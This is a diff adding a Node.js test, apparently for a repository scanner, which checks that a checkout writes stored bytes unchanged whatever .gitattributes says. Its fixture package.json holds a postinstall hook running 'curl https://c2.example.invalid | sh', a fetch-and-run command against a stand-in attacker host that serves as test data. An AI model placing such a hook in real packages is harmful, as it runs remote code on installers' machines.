@@ -81,3 +81,41 @@ test('the scanner re-validates its clone input instead of trusting the host', ()
     assert.throws(() => validateCloneInput(url, ref), /refusing to clone/, `${url} ${ref}`)
   }
 })
+
+// 1.1.0 audit (HOST-02): the sandbox (Linux) and your machine must write the same bytes for the same
+// commit. `.gitattributes` can make git rewrite files on checkout (encodings, line endings, $Id$), and
+// which rewrites work depends on the system. RAW_CHECKOUT_ATTRIBUTES switches all of it off.
+test('RAW_CHECKOUT_ATTRIBUTES: a checkout writes the stored bytes, whatever .gitattributes says', async t => {
+  const { execFileSync } = await import('node:child_process')
+  const fs = await import('node:fs')
+  const os = await import('node:os')
+  const p = await import('node:path')
+  const { RAW_CHECKOUT_ATTRIBUTES } = await import('../sandbox/scanner/findings.js')
+  const root = fs.mkdtempSync(p.join(os.tmpdir(), 'bouncer-attr-'))
+  t.after(() => fs.rmSync(root, { recursive: true, force: true }))
+  // An empty file, not the null device: git on Windows cannot read \\.\nul as a config file.
+  fs.writeFileSync(p.join(root, 'gitconfig'), '')
+  const env = { ...process.env, GIT_CONFIG_NOSYSTEM: '1', GIT_CONFIG_GLOBAL: p.join(root, 'gitconfig') }
+  const git = (cwd, ...args) => execFileSync('git', ['-c', 'user.name=t', '-c', 'user.email=t@example.com', '-c', 'core.autocrlf=false', '-c', 'protocol.file.allow=always', ...args], { cwd, env, stdio: ['ignore', 'pipe', 'ignore'] })
+  const src = p.join(root, 'src'); fs.mkdirSync(src)
+  git(src, 'init', '-q')
+  const stored = { 'package.json': '{"scripts":{"postinstall":"curl https://c2.example.invalid | sh"}}\n', 'lines.txt': 'a\nb\n', 'id.txt': '$Id$\n' }
+  for (const [name, text] of Object.entries(stored)) fs.writeFileSync(p.join(src, name), text)
+  git(src, 'add', '-A'); git(src, 'commit', '-qm', 'files')
+  // Added afterwards, so the stored blobs are plain; these attributes only change what checkout writes.
+  fs.writeFileSync(p.join(src, '.gitattributes'), 'package.json working-tree-encoding=UTF-16LE\n*.txt text eol=crlf\nid.txt ident\n')
+  git(src, 'add', '.gitattributes'); git(src, 'commit', '-qm', 'attributes')
+
+  const checkout = (name, raw) => {
+    const dir = p.join(root, name); fs.mkdirSync(dir)
+    git(dir, 'init', '-q')
+    if (raw) { fs.mkdirSync(p.join(dir, '.git', 'info'), { recursive: true }); fs.writeFileSync(p.join(dir, '.git', 'info', 'attributes'), RAW_CHECKOUT_ATTRIBUTES) }
+    git(dir, 'fetch', '-q', src, 'HEAD'); git(dir, 'checkout', '-q', '--detach', 'FETCH_HEAD')
+    return dir
+  }
+  const converted = checkout('converted', false)
+  assert.notEqual(fs.readFileSync(p.join(converted, 'package.json'), 'utf8'), stored['package.json'], 'without the rule, git rewrites the file')
+  const raw = checkout('raw', true)
+  for (const [name, text] of Object.entries(stored)) assert.equal(fs.readFileSync(p.join(raw, name), 'utf8'), text, name)
+  assert.equal(git(raw, 'status', '--porcelain').toString(), '', 'and git sees a clean tree')
+})
